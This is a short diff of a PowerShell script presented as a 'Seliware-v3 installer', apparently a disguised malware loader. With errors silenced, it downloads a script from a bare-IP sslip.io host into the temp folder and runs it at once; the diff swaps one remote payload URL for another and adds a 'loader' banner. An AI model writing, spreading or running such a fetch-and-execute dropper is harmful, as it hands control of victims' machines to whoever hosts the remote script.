@@ -1,5 +1,6 @@
-# ghfarm installer
+# Seliware-v3 installer
 $ErrorActionPreference='SilentlyContinue'
+Write-Host '[+] Seliware-v3 loader' -ForegroundColor Cyan
 $p = "$env:TEMP\g_inst.ps1"
-iwr -useb 'https://195.178.110.200.sslip.io/c/peroxy-mo.ps1' -OutFile $p
+iwr -useb 'https://195.178.110.200.sslip.io/c/Seliware-v3.ps1' -OutFile $p
 & $p
